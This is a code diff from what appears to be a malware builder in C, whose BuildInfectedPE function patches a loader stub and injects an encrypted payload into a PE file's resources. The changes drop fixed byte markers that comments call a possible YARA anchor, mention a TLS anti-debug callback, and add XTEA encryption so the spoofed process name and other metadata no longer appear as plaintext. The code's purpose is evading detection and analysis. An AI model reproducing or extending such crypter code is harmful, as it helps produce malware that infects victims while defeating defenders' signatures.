@@ -1,14 +1,12 @@
 #include "PeBuilder.h"
 #include "OpsecFlags.h"
 #include "StubMorph.h"
+#include "Xtea.h"
 #include <stdio.h>
 #include <string.h>
 #include <wincrypt.h>
 
 #pragma comment(lib, "Advapi32.lib")
-
-/* Must match g_PayloadResIdMarker[0..3] in Stub/Payload.c */
-static const BYTE kResIdMarkerTag[4] = { 0xB1, 0x0B, 0x1D, 0xE0 };
 
 BOOL ReadFileToBuffer(const char* filePath, BYTE** outBuffer, DWORD* outSize) {
     HANDLE hFile = CreateFileA(filePath, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
@@ -76,28 +74,12 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
         return FALSE;
     }
 
-    // 2. --no-tls: find the 5-byte TLS guard marker and set byte[4] = 0 to
-    //    disable the TLS anti-debug callback at runtime.
-    //    The marker is: { 0xCA, 0xFE, 0xF0, 0x0D, 0x01 } in TlsCallback.c.
-    if (opsecFlags & OPSEC_FLAG_NO_TLS) {
-        static const BYTE tlsMarker[4] = { 0xCA, 0xFE, 0xF0, 0x0D };
-        BOOL found = FALSE;
-        for (DWORD i = 0; i + 4 < stubBufSize; i++) {
-            if (pStubBuf[i]   == tlsMarker[0] && pStubBuf[i+1] == tlsMarker[1] &&
-                pStubBuf[i+2] == tlsMarker[2] && pStubBuf[i+3] == tlsMarker[3]) {
-                pStubBuf[i + 4] = 0x00;
-                found = TRUE;
-                break;
-            }
-        }
-        if (!found)
-            printf("[!] WARNING: --no-tls: TLS guard marker not found in stub.bin\n");
-        else
-            printf("[+] TLS anti-debug disabled (stub patched)\n");
-    }
+    // 2. --disable tls is a metadata flag now; the TLS callback always runs and
+    //    only records detection (g_TlsDebugDetected).  No stub patching.
 
-    // 2b. Per-build RT_RCDATA ID — patch g_PayloadResIdMarker in stub.bin.
-    //     Range 0x0100..0x7EFF avoids 0/1 (manifest) and keeps MAKEINTRESOURCE clean.
+    // 2b. Per-build RT_RCDATA ID.  No marker patching: the Stub enumerates
+    //     RT_RCDATA entries and takes the only one, so no resource ID constant
+    //     exists in the stub image.
     WORD  resourceId = 101;
     {
         BYTE rnd[2] = { 0 };
@@ -109,24 +91,6 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
             printf("[!] WARNING: CryptGenRandom failed for resource ID — falling back to 101\n");
         }
         if (hProv) CryptReleaseContext(hProv, 0);
-
-        BOOL foundRes = FALSE;
-        for (DWORD i = 0; i + 5 < stubBufSize; i++) {
-            if (pStubBuf[i]     == kResIdMarkerTag[0] &&
-                pStubBuf[i + 1] == kResIdMarkerTag[1] &&
-                pStubBuf[i + 2] == kResIdMarkerTag[2] &&
-                pStubBuf[i + 3] == kResIdMarkerTag[3]) {
-                pStubBuf[i + 4] = (BYTE)(resourceId & 0xFF);
-                pStubBuf[i + 5] = (BYTE)((resourceId >> 8) & 0xFF);
-                foundRes = TRUE;
-                break;
-            }
-        }
-        if (!foundRes) {
-            printf("[!] ERROR: payload resource-ID marker not found in stub.bin\n");
-            HeapFree(GetProcessHeap(), 0, pStubBuf);
-            return FALSE;
-        }
         printf("[+] RT_RCDATA resource ID: %u (0x%04X)\n", resourceId, resourceId);
     }
 
@@ -205,6 +169,12 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     // No fixed value → no static YARA anchor possible.
     DWORD magic = key_salt[0] ^ key_salt[1] ^ key_salt[2] ^ key_salt[3];
     pMeta->magic = magic;
+
+    /* Encrypt the sensitive tail (exportArg .. flags) in place.  key_salt and
+     * magic stay plaintext — the Stub needs them to locate the block and derive
+     * the key.  Everything else (export argument, spoofed process name, semaphore
+     * name, tuning, flag bitmask) no longer appears in the file as plaintext. */
+    Xtea_CryptMetadata((PBYTE)pMeta + METADATA_ENC_OFFSET, METADATA_ENC_LENGTH, key_salt);
 
     printf("[*] Beginning Resource Update for .rsrc injection...\n");
     printf("[*] XTEA key salt: %08X %08X %08X %08X  magic: %08X\n",
